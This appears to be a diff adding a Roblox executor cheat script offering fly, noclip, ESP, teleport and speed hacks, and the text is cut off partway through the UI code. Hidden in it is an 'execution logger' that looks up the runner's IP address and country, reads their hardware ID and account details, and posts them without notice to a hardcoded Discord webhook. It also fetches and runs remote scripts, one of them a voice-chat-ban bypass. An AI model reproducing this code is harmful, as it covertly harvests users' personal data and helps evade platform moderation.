@@ -1,0 +1,4012 @@
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local HttpService = game:GetService("HttpService")
+local TeleportService = game:GetService("TeleportService")
+local MarketplaceService = game:GetService("MarketplaceService")
+local TweenService = game:GetService("TweenService")
+local StarterGui = game:GetService("StarterGui")
+local CoreGui = game:GetService("CoreGui")
+local GuiService = game:GetService("GuiService")
+
+local player = Players.LocalPlayer
+local camera = workspace.CurrentCamera
+
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578319671168598100/kytacG4piO1AoF4DLi_vXZh96fhzn7fG0SFRHsggTB0Palh0KR9MSIgf_k5XWn-EdQXS"
+
+local FOLDER_NAME = "ClientToolsConfig"
+local FILE_PATH = FOLDER_NAME .. "/config.json"
+
+local AUTO_FISH_URL = "https://raw.githubusercontent.com/kinzzv/kinrblx/refs/heads/main/Auto%20Fish%20IDH"
+local BYPASS_VC_URL = "https://scriptblox.com/raw/Universal-Script-KEYLESS-Anti-Voice-Chat-Ban-Bypass-232189"
+
+local RAW_LOADER_CODE = [[
+	local path = "ClientToolsConfig/universal_script_loader.lua"
+	if type(isfile) == "function" and type(readfile) == "function" and isfile(path) then
+		local ok, src = pcall(readfile, path)
+		if ok and type(src) == "string" and #src > 0 then
+			local fn = loadstring(src)
+			if fn then fn() end
+		end
+	end
+]]
+
+local IS_MOBILE = UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled
+
+local function getHttpRequestFunc()
+	if type(request) == "function" then
+		return request
+	elseif type(http_request) == "function" then
+		return http_request
+	elseif syn and type(syn.request) == "function" then
+		return syn.request
+	elseif http and type(http.request) == "function" then
+		return http.request
+	elseif fluxus and type(fluxus.request) == "function" then
+		return fluxus.request
+	end
+	return nil
+end
+
+local function detectDeviceType()
+	if GuiService:IsTenFootInterface() then
+		return "Console"
+	elseif UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled then
+		return "Mobile (Android / iOS)"
+	elseif UserInputService.TouchEnabled and UserInputService.KeyboardEnabled then
+		return "Tablet / Touchscreen PC"
+	else
+		return "PC (Windows / Mac)"
+	end
+end
+
+local function detectExecutorName()
+	if type(identifyexecutor) == "function" then
+		local ok, name, ver = pcall(identifyexecutor)
+		if ok and name then
+			return ver and (tostring(name) .. " (" .. tostring(ver) .. ")") or tostring(name)
+		end
+	end
+	if type(getexecutorname) == "function" then
+		local ok, name = pcall(getexecutorname)
+		if ok and name then
+			return tostring(name)
+		end
+	end
+	if syn then return "Synapse X" end
+	if fluxus then return "Fluxus" end
+	if KRNL_LOADED then return "Krnl" end
+	return "Unknown Executor"
+end
+
+local function getHardwareId()
+	if type(gethwid) == "function" then
+		local ok, id = pcall(gethwid)
+		if ok and id and tostring(id) ~= "" then
+			return tostring(id)
+		end
+	end
+	if type(get_hwid) == "function" then
+		local ok, id = pcall(get_hwid)
+		if ok and id and tostring(id) ~= "" then
+			return tostring(id)
+		end
+	end
+	local okRbx, clientId = pcall(function()
+		return game:GetService("RbxAnalyticsService"):GetClientId()
+	end)
+	if okRbx and clientId and tostring(clientId) ~= "" then
+		return tostring(clientId)
+	end
+	return "Unavailable"
+end
+
+local function sendExecutionWebhook()
+	task.spawn(function()
+		local reqFunc = getHttpRequestFunc()
+		if not reqFunc then return end
+
+		local ipAddress = "Unavailable"
+		local countryName = "Unknown"
+
+		local okIp, ipResp = pcall(function()
+			return reqFunc({
+				Url = "http://ip-api.com/json/?fields=status,country,countryCode,query",
+				Method = "GET"
+			})
+		end)
+
+		if okIp and ipResp and ipResp.Body then
+			local okParse, geo = pcall(function()
+				return HttpService:JSONDecode(ipResp.Body)
+			end)
+			if okParse and type(geo) == "table" and geo.status == "success" then
+				ipAddress = tostring(geo.query or "Unavailable")
+				if geo.country and geo.countryCode then
+					countryName = tostring(geo.country) .. " (" .. tostring(geo.countryCode) .. ")"
+				elseif geo.country then
+					countryName = tostring(geo.country)
+				end
+			end
+		end
+
+		if ipAddress == "Unavailable" then
+			local okIp2, ipResp2 = pcall(function()
+				return reqFunc({
+					Url = "https://ipwho.is/",
+					Method = "GET"
+				})
+			end)
+			if okIp2 and ipResp2 and ipResp2.Body then
+				local okParse2, geo2 = pcall(function()
+					return HttpService:JSONDecode(ipResp2.Body)
+				end)
+				if okParse2 and type(geo2) == "table" and geo2.success then
+					ipAddress = tostring(geo2.ip or "Unavailable")
+					if geo2.country and geo2.country_code then
+						countryName = tostring(geo2.country) .. " (" .. tostring(geo2.country_code) .. ")"
+					elseif geo2.country then
+						countryName = tostring(geo2.country)
+					end
+				end
+			end
+		end
+
+		local gameName = "Unknown Map"
+		pcall(function()
+			local info = MarketplaceService:GetProductInfo(game.PlaceId)
+			if info and info.Name then
+				gameName = info.Name
+			end
+		end)
+
+		local avatarThumb = ""
+		pcall(function()
+			local thumbUrl = string.format(
+				"https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=%d&size=150x150&format=Png&isCircular=false",
+				player.UserId
+			)
+			local tResp = reqFunc({ Url = thumbUrl, Method = "GET" })
+			if tResp and tResp.Body then
+				local tData = HttpService:JSONDecode(tResp.Body)
+				if tData and tData.data and tData.data[1] and tData.data[1].imageUrl then
+					avatarThumb = tData.data[1].imageUrl
+				end
+			end
+		end)
+
+		local jobIdStr = (#tostring(game.JobId) > 0) and tostring(game.JobId) or "Private / Studio Server"
+		local joinScript = string.format(
+			'game:GetService("TeleportService"):TeleportToPlaceInstance(%d, "%s", game.Players.LocalPlayer)',
+			game.PlaceId,
+			tostring(game.JobId)
+		)
+
+		local payload = {
+			username = "Universal Script Logs",
+			embeds = {
+				{
+					title = "Universal Script Executed",
+					color = 9087204,
+					thumbnail = avatarThumb ~= "" and { url = avatarThumb } or nil,
+					fields = {
+						{
+							name = "Roblox Account",
+							value = string.format(
+								"**Display Name:** %s\n**Username:** @%s\n**User ID:** `%d`\n**Profile:** [View Profile](https://www.roblox.com/users/%d/profile)",
+								player.DisplayName,
+								player.Name,
+								player.UserId,
+								player.UserId
+							),
+							inline = false
+						},
+						{
+							name = "Device",
+							value = "`" .. detectDeviceType() .. "`",
+							inline = true
+						},
+						{
+							name = "Executor",
+							value = "`" .. detectExecutorName() .. "`",
+							inline = true
+						},
+						{
+							name = "Country",
+							value = "`" .. countryName .. "`",
+							inline = true
+						},
+						{
+							name = "IP Address",
+							value = "||`" .. ipAddress .. "`||",
+							inline = true
+						},
+						{
+							name = "HWID",
+							value = "||`" .. getHardwareId() .. "`||",
+							inline = false
+						},
+						{
+							name = "Game / Map Info",
+							value = string.format(
+								"**Map Name:** %s\n**Place ID:** `%d`\n**Job ID:** `%s`\n**Map Link:** [Open Game](https://www.roblox.com/games/%d)",
+								gameName,
+								game.PlaceId,
+								jobIdStr,
+								game.PlaceId
+							),
+							inline = false
+						},
+						{
+							name = "Quick Join Server (Lua)",
+							value = "```lua\n" .. joinScript .. "\n```",
+							inline = false
+						}
+					},
+					footer = {
+						text = "Universal Script by: kins • Execution Logger"
+					},
+					timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
+				}
+			}
+		}
+
+		pcall(function()
+			reqFunc({
+				Url = WEBHOOK_URL,
+				Method = "POST",
+				Headers = {
+					["Content-Type"] = "application/json"
+				},
+				Body = HttpService:JSONEncode(payload)
+			})
+		end)
+	end)
+end
+
+local palette = {
+	{ name = "Crimson Red", color = Color3.fromRGB(235, 55, 65) },
+	{ name = "Neon Red", color = Color3.fromRGB(255, 30, 30) },
+	{ name = "Coral Pink", color = Color3.fromRGB(255, 105, 135) },
+	{ name = "Sunset Orange", color = Color3.fromRGB(255, 125, 40) },
+	{ name = "Amber Gold", color = Color3.fromRGB(255, 190, 45) },
+	{ name = "Lemon Yellow", color = Color3.fromRGB(250, 240, 65) },
+	{ name = "Lime Green", color = Color3.fromRGB(130, 245, 55) },
+	{ name = "Emerald Mint", color = Color3.fromRGB(0, 235, 145) },
+	{ name = "Aqua Cyan", color = Color3.fromRGB(0, 225, 255) },
+	{ name = "Sky Blue", color = Color3.fromRGB(75, 175, 255) },
+	{ name = "Electric Blue", color = Color3.fromRGB(45, 105, 255) },
+	{ name = "Royal Indigo", color = Color3.fromRGB(115, 85, 255) },
+	{ name = "Neon Purple", color = Color3.fromRGB(185, 65, 255) },
+	{ name = "Magenta Rose", color = Color3.fromRGB(245, 55, 195) },
+	{ name = "Pure White", color = Color3.fromRGB(250, 250, 255) },
+	{ name = "Obsidian Black", color = Color3.fromRGB(22, 24, 30) },
+}
+
+local DEFAULT_FREECAM_SPEED = 40
+local DEFAULT_FLY_SPEED = 75
+local DEFAULT_WALK_SPEED = 16
+local DEFAULT_JUMP_POWER = 50
+
+local Config = {
+	Keybinds = {
+		HideGUI = nil,
+		CommandBar = nil,
+		HideGUIsV1 = nil,
+		HideGUIsV2 = nil,
+		Rejoin = nil,
+		Freecam = nil,
+		ClickTP = nil,
+		NoClip = nil,
+		ESP = nil,
+		Fly = nil,
+		WalkSpeed = nil,
+		JumpPower = nil,
+	},
+	Menu = {
+		Transparency = 0.18,
+	},
+	HideGUIs = {
+		Mode = "None",
+	},
+	Movement = {
+		WalkSpeedEnabled = false,
+		JumpPowerEnabled = false,
+		WalkSpeed = DEFAULT_WALK_SPEED,
+		JumpPower = DEFAULT_JUMP_POWER,
+	},
+	Spectate = {
+		TargetPlayer = nil,
+	},
+	Freecam = {
+		Enabled = false,
+		Speed = DEFAULT_FREECAM_SPEED,
+		FastMultiplier = 2.2,
+		SlowMultiplier = 0.35,
+		Sensitivity = 0.18,
+		LookSmoothness = 45,
+		MoveSmoothness = 14,
+	},
+	ClickTP = {
+		HoldingKey = false,
+	},
+	NoClip = {
+		Enabled = false,
+	},
+	ESP = {
+		Enabled = false,
+		Chams = true,
+		ShowUsername = true,
+		ShowDisplayName = true,
+		ChamsColor = palette[1].color,
+		DisplayNameColor = Color3.fromRGB(255, 255, 255),
+		UsernameColor = Color3.fromRGB(200, 205, 215),
+		ColorIndex = 1,
+	},
+	Fly = {
+		Enabled = false,
+		Speed = DEFAULT_FLY_SPEED,
+	},
+	AutoFish = {
+		Loaded = false,
+		Loading = false,
+	},
+	BypassVC = {
+		Loaded = false,
+		Loading = false,
+	},
+	Rejoining = false,
+}
+
+local serverOriginalWalkSpeed = DEFAULT_WALK_SPEED
+local serverOriginalJumpPower = DEFAULT_JUMP_POWER
+local serverOriginalUseJumpPower = true
+local isApplyingCustomStat = false
+
+local THEME = {
+	WindowBg = Color3.fromRGB(16, 19, 25),
+	SidebarBg = Color3.fromRGB(13, 16, 22),
+	CardBg = Color3.fromRGB(11, 13, 18),
+	PillBg = Color3.fromRGB(26, 30, 39),
+	DropdownBg = Color3.fromRGB(18, 22, 30),
+	TabActiveBg = Color3.fromRGB(27, 32, 42),
+	SwitchOff = Color3.fromRGB(45, 51, 64),
+	SwitchOn = Color3.fromRGB(122, 162, 204),
+	Knob = Color3.fromRGB(245, 247, 252),
+	AccentBar = Color3.fromRGB(138, 168, 228),
+	Stroke = Color3.fromRGB(32, 37, 48),
+	TextMain = Color3.fromRGB(240, 243, 249),
+	TextSub = Color3.fromRGB(132, 140, 156),
+	TextSection = Color3.fromRGB(96, 104, 120),
+	BtnAction = Color3.fromRGB(24, 28, 37),
+	BtnInjected = Color3.fromRGB(46, 138, 102),
+}
+
+local listeningKeybindAction = nil
+
+local isMinimized = IS_MOBILE
+local isFullyHidden = false
+local isCommandBarOpen = false
+local isColorDropdownOpen = false
+local isPlayerPickerOpen = false
+local playerPickerMode = "Teleport"
+local activeTab = "Movement"
+
+local UIRefs = {
+	Tabs = {},
+	Pages = {},
+	Switches = {},
+	KeyBtns = {},
+	SearchableItems = {},
+	ColorOptionRows = {},
+	TransparentTargets = {},
+}
+
+local refreshGUIState
+local refreshAllESP
+local clearAllESP
+local startFly
+local stopFly
+local setFreecam
+local setNoClip
+local setFly
+local setESP
+local setHideGUIsMode
+local setWalkSpeedEnabled
+local setJumpPowerEnabled
+local applyWalkSpeedToChar
+local applyJumpPowerToChar
+local resetCharacterAndStats
+local applyMenuTransparency
+local updateWindowVisibility
+local setMinimizedToLogo
+local togglePcHideMenu
+local setCommandBarOpen
+local switchTab
+local runAutoFishScript
+local runBypassVCScript
+local triggerRejoin
+local setColorDropdownOpen
+local teleportToPlayer
+local spectatePlayer
+local stopSpectate
+local refreshPlayerPickerList
+
+local function hasFileIO()
+	return type(writefile) == "function"
+		and type(readfile) == "function"
+		and type(isfile) == "function"
+end
+
+local function ensureFolder()
+	if type(makefolder) == "function" and type(isfolder) == "function" then
+		pcall(function()
+			if not isfolder(FOLDER_NAME) then
+				makefolder(FOLDER_NAME)
+			end
+		end)
+	end
+end
+
+local function getQueueTeleportFunc()
+	if type(queue_on_teleport) == "function" then
+		return queue_on_teleport
+	elseif syn and type(syn.queue_on_teleport) == "function" then
+		return syn.queue_on_teleport
+	elseif fluxus and type(fluxus.queue_on_teleport) == "function" then
+		return fluxus.queue_on_teleport
+	end
+	return nil
+end
+
+local function copyToClipboard(text)
+	if type(setclipboard) == "function" then
+		pcall(setclipboard, tostring(text))
+		return true
+	elseif type(toclipboard) == "function" then
+		pcall(toclipboard, tostring(text))
+		return true
+	end
+	return false
+end
+
+local function serializeKey(kc)
+	return kc and kc.Name or "None"
+end
+
+local function serializeConfig()
+	return {
+		Keybinds = {
+			HideGUI = serializeKey(Config.Keybinds.HideGUI),
+			CommandBar = serializeKey(Config.Keybinds.CommandBar),
+			HideGUIsV1 = serializeKey(Config.Keybinds.HideGUIsV1),
+			HideGUIsV2 = serializeKey(Config.Keybinds.HideGUIsV2),
+			Rejoin = serializeKey(Config.Keybinds.Rejoin),
+			Freecam = serializeKey(Config.Keybinds.Freecam),
+			ClickTP = serializeKey(Config.Keybinds.ClickTP),
+			NoClip = serializeKey(Config.Keybinds.NoClip),
+			ESP = serializeKey(Config.Keybinds.ESP),
+			Fly = serializeKey(Config.Keybinds.Fly),
+			WalkSpeed = serializeKey(Config.Keybinds.WalkSpeed),
+			JumpPower = serializeKey(Config.Keybinds.JumpPower),
+		}
+	}
+end
+
+local function applySerializedConfig(data)
+	if type(data) ~= "table" then return end
+
+	if type(data.Keybinds) == "table" then
+		for actionName, keyName in pairs(data.Keybinds) do
+			if keyName == "None" or keyName == "" then
+				Config.Keybinds[actionName] = nil
+			elseif type(keyName) == "string" then
+				local ok, enumVal = pcall(function()
+					return Enum.KeyCode[keyName]
+				end)
+				if ok and typeof(enumVal) == "EnumItem" then
+					Config.Keybinds[actionName] = enumVal
+				end
+			end
+		end
+	end
+end
+
+local function saveConfigNow()
+	local encoded = HttpService:JSONEncode(serializeConfig())
+
+	pcall(function()
+		player:SetAttribute("ExecutorSavedKeybinds", encoded)
+	end)
+
+	if not hasFileIO() then return false end
+	ensureFolder()
+
+	local ok = pcall(function()
+		writefile(FILE_PATH, encoded)
+	end)
+	return ok
+end
+
+local saveQueued = false
+local function autoSaveKeybinds()
+	if saveQueued then return end
+	saveQueued = true
+	task.delay(0.15, function()
+		saveQueued = false
+		saveConfigNow()
+	end)
+end
+
+local function loadConfigFromExecutor()
+	if hasFileIO() then
+		local exists = false
+		pcall(function()
+			exists = isfile(FILE_PATH)
+		end)
+		if exists then
+			local okRead, content = pcall(function()
+				return readfile(FILE_PATH)
+			end)
+			if okRead and type(content) == "string" and #content > 0 then
+				local okDecode, decoded = pcall(function()
+					return HttpService:JSONDecode(content)
+				end)
+				if okDecode and type(decoded) == "table" then
+					applySerializedConfig(decoded)
+					return true
+				end
+			end
+		end
+	end
+
+	local attrJson = player:GetAttribute("ExecutorSavedKeybinds")
+	if type(attrJson) == "string" and #attrJson > 0 then
+		local okDecode, decoded = pcall(function()
+			return HttpService:JSONDecode(attrJson)
+		end)
+		if okDecode and type(decoded) == "table" then
+			applySerializedConfig(decoded)
+			return true
+		end
+	end
+
+	return false
+end
+
+local savedGuiStates = {}
+local savedCoreGuiTypes = {}
+local guiAddedConnections = {}
+
+local function hideSingleGuiObject(guiObj)
+	if not guiObj or not guiObj:IsA("LayerCollector") then return end
+	if UIRefs.ScreenGui and (guiObj == UIRefs.ScreenGui or guiObj:IsDescendantOf(UIRefs.ScreenGui)) then
+		return
+	end
+	if UIRefs.CommandScreenGui and (guiObj == UIRefs.CommandScreenGui or guiObj:IsDescendantOf(UIRefs.CommandScreenGui)) then
+		return
+	end
+	if savedGuiStates[guiObj] == nil then
+		savedGuiStates[guiObj] = guiObj.Enabled
+	end
+	guiObj.Enabled = false
+end
+
+local function restoreHiddenGuis()
+	for _, conn in ipairs(guiAddedConnections) do
+		conn:Disconnect()
+	end
+	table.clear(guiAddedConnections)
+
+	for coreType, wasEnabled in pairs(savedCoreGuiTypes) do
+		pcall(function()
+			StarterGui:SetCoreGuiEnabled(coreType, wasEnabled)
+		end)
+	end
+	table.clear(savedCoreGuiTypes)
+
+	for guiObj, wasEnabled in pairs(savedGuiStates) do
+		if guiObj and guiObj.Parent then
+			pcall(function()
+				guiObj.Enabled = wasEnabled
+			end)
+		end
+	end
+	table.clear(savedGuiStates)
+end
+
+setHideGUIsMode = function(newMode)
+	restoreHiddenGuis()
+	Config.HideGUIs.Mode = newMode
+
+	if newMode == "V1" then
+		for _, coreType in ipairs(Enum.CoreGuiType:GetEnumItems()) do
+			if coreType ~= Enum.CoreGuiType.All then
+				local okGet, wasEnabled = pcall(function()
+					return StarterGui:GetCoreGuiEnabled(coreType)
+				end)
+				if okGet then
+					savedCoreGuiTypes[coreType] = wasEnabled
+				end
+				pcall(function()
+					StarterGui:SetCoreGuiEnabled(coreType, false)
+				end)
+			end
+		end
+
+		local pGui = player:FindFirstChildOfClass("PlayerGui")
+		if pGui then
+			for _, child in ipairs(pGui:GetChildren()) do
+				hideSingleGuiObject(child)
+			end
+			table.insert(guiAddedConnections, pGui.ChildAdded:Connect(function(child)
+				if Config.HideGUIs.Mode == "V1" then
+					task.defer(hideSingleGuiObject, child)
+				end
+			end))
+		end
+
+		local hiddenContainer = nil
+		pcall(function()
+			if gethui then
+				hiddenContainer = gethui()
+			end
+		end)
+		if hiddenContainer then
+			for _, child in ipairs(hiddenContainer:GetChildren()) do
+				hideSingleGuiObject(child)
+			end
+			table.insert(guiAddedConnections, hiddenContainer.ChildAdded:Connect(function(child)
+				if Config.HideGUIs.Mode == "V1" then
+					task.defer(hideSingleGuiObject, child)
+				end
+			end))
+		end
+
+		pcall(function()
+			for _, child in ipairs(CoreGui:GetChildren()) do
+				hideSingleGuiObject(child)
+			end
+			table.insert(guiAddedConnections, CoreGui.ChildAdded:Connect(function(child)
+				if Config.HideGUIs.Mode == "V1" then
+					task.defer(hideSingleGuiObject, child)
+				end
+			end))
+		end)
+
+	elseif newMode == "V2" then
+		local pGui = player:FindFirstChildOfClass("PlayerGui")
+		if pGui then
+			for _, child in ipairs(pGui:GetChildren()) do
+				hideSingleGuiObject(child)
+			end
+			table.insert(guiAddedConnections, pGui.ChildAdded:Connect(function(child)
+				if Config.HideGUIs.Mode == "V2" then
+					task.defer(hideSingleGuiObject, child)
+				end
+			end))
+		end
+	end
+
+	refreshGUIState()
+end
+
+local function getCharacter()
+	return player.Character or player.CharacterAdded:Wait()
+end
+
+local function getHumanoid(char)
+	return char and char:FindFirstChildOfClass("Humanoid")
+end
+
+local function getRoot(char)
+	return char and char:FindFirstChild("HumanoidRootPart")
+end
+
+local function keyName(kc)
+	return kc and kc.Name or "None"
+end
+
+local function isUserTyping()
+	return UserInputService:GetFocusedTextBox() ~= nil
+end
+
+local function findPlayerByQuery(query)
+	local q = string.lower((query or ""):gsub("^%s+", ""):gsub("%s+$", ""))
+	if q == "" then return nil end
+
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player and string.lower(plr.Name) == q then
+			return plr
+		end
+	end
+
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player and string.lower(plr.DisplayName) == q then
+			return plr
+		end
+	end
+
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player and string.sub(string.lower(plr.Name), 1, #q) == q then
+			return plr
+		end
+	end
+
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player and string.sub(string.lower(plr.DisplayName), 1, #q) == q then
+			return plr
+		end
+	end
+
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player then
+			if string.find(string.lower(plr.Name), q, 1, true)
+				or string.find(string.lower(plr.DisplayName), q, 1, true) then
+				return plr
+			end
+		end
+	end
+
+	return nil
+end
+
+teleportToPlayer = function(targetPlayer)
+	if not targetPlayer or targetPlayer == player then return false end
+	local myChar = getCharacter()
+	local myRoot = getRoot(myChar)
+	local targetChar = targetPlayer.Character
+	local targetRoot = getRoot(targetChar)
+	if not myRoot or not targetRoot then return false end
+
+	myRoot.AssemblyLinearVelocity = Vector3.zero
+	myRoot.CFrame = targetRoot.CFrame * CFrame.new(0, 0, 3)
+	return true
+end
+
+local spectateCharConn = nil
+spectatePlayer = function(targetPlayer)
+	if not targetPlayer or targetPlayer == player then return false end
+
+	if Config.Freecam.Enabled then
+		setFreecam(false)
+	end
+
+	Config.Spectate.TargetPlayer = targetPlayer
+	if spectateCharConn then
+		spectateCharConn:Disconnect()
+		spectateCharConn = nil
+	end
+
+	local function attachCamToTarget()
+		if Config.Spectate.TargetPlayer ~= targetPlayer then return end
+		local tChar = targetPlayer.Character
+		local tHum = getHumanoid(tChar)
+		local tRoot = getRoot(tChar)
+		camera.CameraType = Enum.CameraType.Custom
+		if tHum then
+			camera.CameraSubject = tHum
+		elseif tRoot then
+			camera.CameraSubject = tRoot
+		end
+	end
+
+	attachCamToTarget()
+	spectateCharConn = targetPlayer.CharacterAdded:Connect(function()
+		task.wait(0.2)
+		attachCamToTarget()
+	end)
+
+	refreshGUIState()
+	return true
+end
+
+stopSpectate = function()
+	Config.Spectate.TargetPlayer = nil
+	if spectateCharConn then
+		spectateCharConn:Disconnect()
+		spectateCharConn = nil
+	end
+
+	if not Config.Freecam.Enabled then
+		camera.CameraType = Enum.CameraType.Custom
+		local myHum = getHumanoid(player.Character)
+		if myHum then
+			camera.CameraSubject = myHum
+		end
+	end
+
+	refreshGUIState()
+end
+
+applyWalkSpeedToChar = function(val)
+	Config.Movement.WalkSpeed = val
+	if not Config.Movement.WalkSpeedEnabled or Config.Freecam.Enabled then
+		return
+	end
+	local hum = getHumanoid(player.Character)
+	if hum then
+		isApplyingCustomStat = true
+		hum.WalkSpeed = val
+		isApplyingCustomStat = false
+	end
+end
+
+applyJumpPowerToChar = function(val)
+	Config.Movement.JumpPower = val
+	if not Config.Movement.JumpPowerEnabled or Config.Freecam.Enabled then
+		return
+	end
+	local hum = getHumanoid(player.Character)
+	if hum then
+		isApplyingCustomStat = true
+		pcall(function()
+			hum.UseJumpPower = true
+		end)
+		hum.JumpPower = val
+		isApplyingCustomStat = false
+	end
+end
+
+setWalkSpeedEnabled = function(state)
+	Config.Movement.WalkSpeedEnabled = state
+	local hum = getHumanoid(player.Character)
+
+	if state then
+		if hum then
+			serverOriginalWalkSpeed = hum.WalkSpeed
+		end
+		applyWalkSpeedToChar(Config.Movement.WalkSpeed)
+	else
+		if hum and not Config.Freecam.Enabled then
+			isApplyingCustomStat = true
+			hum.WalkSpeed = serverOriginalWalkSpeed
+			isApplyingCustomStat = false
+		end
+	end
+
+	refreshGUIState()
+end
+
+setJumpPowerEnabled = function(state)
+	Config.Movement.JumpPowerEnabled = state
+	local hum = getHumanoid(player.Character)
+
+	if state then
+		if hum then
+			pcall(function()
+				serverOriginalUseJumpPower = hum.UseJumpPower
+			end)
+			serverOriginalJumpPower = hum.JumpPower
+		end
+		applyJumpPowerToChar(Config.Movement.JumpPower)
+	else
+		if hum and not Config.Freecam.Enabled then
+			isApplyingCustomStat = true
+			pcall(function()
+				hum.UseJumpPower = serverOriginalUseJumpPower
+			end)
+			hum.JumpPower = serverOriginalJumpPower
+			isApplyingCustomStat = false
+		end
+	end
+
+	refreshGUIState()
+end
+
+resetCharacterAndStats = function()
+	Config.Freecam.Speed = DEFAULT_FREECAM_SPEED
+	Config.Fly.Speed = DEFAULT_FLY_SPEED
+	Config.Movement.WalkSpeed = DEFAULT_WALK_SPEED
+	Config.Movement.JumpPower = DEFAULT_JUMP_POWER
+	Config.Movement.WalkSpeedEnabled = false
+	Config.Movement.JumpPowerEnabled = false
+
+	if Config.Spectate.TargetPlayer then
+		stopSpectate()
+	end
+	if Config.Freecam.Enabled then
+		setFreecam(false)
+	end
+	if Config.Fly.Enabled then
+		setFly(false)
+	end
+	if Config.NoClip.Enabled then
+		setNoClip(false)
+	end
+
+	local char = player.Character
+	local hum = getHumanoid(char)
+	local root = getRoot(char)
+	if root then
+		root.Anchored = false
+		root.AssemblyLinearVelocity = Vector3.zero
+	end
+	if hum then
+		hum.PlatformStand = false
+		isApplyingCustomStat = true
+		pcall(function()
+			hum.UseJumpPower = serverOriginalUseJumpPower
+		end)
+		hum.WalkSpeed = serverOriginalWalkSpeed
+		hum.JumpPower = serverOriginalJumpPower
+		isApplyingCustomStat = false
+	end
+
+	if UIRefs.FreecamSpeedSync then UIRefs.FreecamSpeedSync() end
+	if UIRefs.FlySpeedSync then UIRefs.FlySpeedSync() end
+	if UIRefs.WalkSpeedSync then UIRefs.WalkSpeedSync() end
+	if UIRefs.JumpPowerSync then UIRefs.JumpPowerSync() end
+	refreshGUIState()
+end
+
+local function updateSwitchVisual(switchObj, isOn, instant)
+	if not switchObj then return end
+	local targetBg = isOn and THEME.SwitchOn or THEME.SwitchOff
+	local targetPos = isOn and UDim2.new(1, -17, 0.5, 0) or UDim2.new(0, 3, 0.5, 0)
+
+	if instant then
+		switchObj.Track.BackgroundColor3 = targetBg
+		switchObj.Knob.Position = targetPos
+	else
+		TweenService:Create(switchObj.Track, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+			BackgroundColor3 = targetBg
+		}):Play()
+		TweenService:Create(switchObj.Knob, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+			Position = targetPos
+		}):Play()
+	end
+end
+
+local function styleKeyPill(btn, actionName)
+	if not btn then return end
+	if listeningKeybindAction == actionName then
+		btn.Text = "..."
+		btn.TextColor3 = Color3.fromRGB(255, 220, 100)
+	else
+		btn.Text = keyName(Config.Keybinds[actionName])
+		btn.TextColor3 = THEME.TextSub
+	end
+end
+
+local function styleScriptButton(btn, stateObj, defaultLabel)
+	if not btn then return end
+	if stateObj.Loading then
+		btn.Text = defaultLabel .. " (Loading...)"
+		btn.BackgroundColor3 = Color3.fromRGB(165, 115, 42)
+		btn.TextColor3 = Color3.new(1, 1, 1)
+		btn.Active = false
+		btn.AutoButtonColor = false
+	elseif stateObj.Loaded then
+		btn.Text = defaultLabel .. " (Injected)"
+		btn.BackgroundColor3 = THEME.BtnInjected
+		btn.TextColor3 = Color3.new(1, 1, 1)
+	else
+		btn.Text = defaultLabel
+		btn.BackgroundColor3 = THEME.BtnAction
+		btn.TextColor3 = THEME.TextMain
+		btn.Active = true
+		btn.AutoButtonColor = true
+	end
+end
+
+setColorDropdownOpen = function(state)
+	isColorDropdownOpen = state
+	if UIRefs.ColorDropdownList then
+		UIRefs.ColorDropdownList.Visible = state
+	end
+	if UIRefs.ColorArrow then
+		UIRefs.ColorArrow.Text = state and "^" or "v"
+	end
+end
+
+applyMenuTransparency = function(val)
+	local clamped = math.clamp(val, 0, 0.85)
+	Config.Menu.Transparency = clamped
+
+	for _, item in ipairs(UIRefs.TransparentTargets) do
+		if item.Obj and item.Obj.Parent then
+			item.Obj.BackgroundTransparency = math.clamp(clamped * item.Factor, 0, 0.90)
+		end
+	end
+
+	if UIRefs.TransparencySync then
+		UIRefs.TransparencySync()
+	end
+end
+
+updateWindowVisibility = function()
+	if not UIRefs.ScreenGui then return end
+
+	if isFullyHidden and not IS_MOBILE then
+		UIRefs.ScreenGui.Enabled = false
+		return
+	end
+
+	UIRefs.ScreenGui.Enabled = true
+	if UIRefs.MainFrame then
+		UIRefs.MainFrame.Visible = not isMinimized
+	end
+	if UIRefs.FloatingLogo then
+		UIRefs.FloatingLogo.Visible = isMinimized
+	end
+end
+
+setMinimizedToLogo = function(minimized)
+	isMinimized = minimized
+	isFullyHidden = false
+	if minimized then
+		setColorDropdownOpen(false)
+		isPlayerPickerOpen = false
+		if UIRefs.PlayerPickerPanel then
+			UIRefs.PlayerPickerPanel.Visible = false
+		end
+	end
+	updateWindowVisibility()
+end
+
+togglePcHideMenu = function()
+	if IS_MOBILE then return end
+
+	if isMinimized then
+		isMinimized = false
+		isFullyHidden = false
+	else
+		isFullyHidden = not isFullyHidden
+	end
+
+	if isFullyHidden then
+		setColorDropdownOpen(false)
+		isPlayerPickerOpen = false
+		if UIRefs.PlayerPickerPanel then
+			UIRefs.PlayerPickerPanel.Visible = false
+		end
+	end
+	updateWindowVisibility()
+end
+
+switchTab = function(tabName)
+	activeTab = tabName
+	setColorDropdownOpen(false)
+	isPlayerPickerOpen = false
+	if UIRefs.PlayerPickerPanel then
+		UIRefs.PlayerPickerPanel.Visible = false
+	end
+
+	if UIRefs.HeaderTitle then
+		UIRefs.HeaderTitle.Text = tabName
+	end
+	if UIRefs.HeaderSub then
+		local descMap = {
+			Movement = "Freecam, flight, teleport, spectate & speed",
+			Visuals = "Player highlights & nameplates",
+			Utility = "Menu appearance, command bar, hide GUIs & scripts",
+			Info = "Current game server details & identifiers",
+		}
+		UIRefs.HeaderSub.Text = descMap[tabName] or ""
+	end
+
+	for name, page in pairs(UIRefs.Pages) do
+		page.Visible = (name == tabName)
+	end
+
+	for name, tabData in pairs(UIRefs.Tabs) do
+		local isSelected = (name == tabName)
+		tabData.Button.BackgroundColor3 = isSelected and THEME.TabActiveBg or THEME.SidebarBg
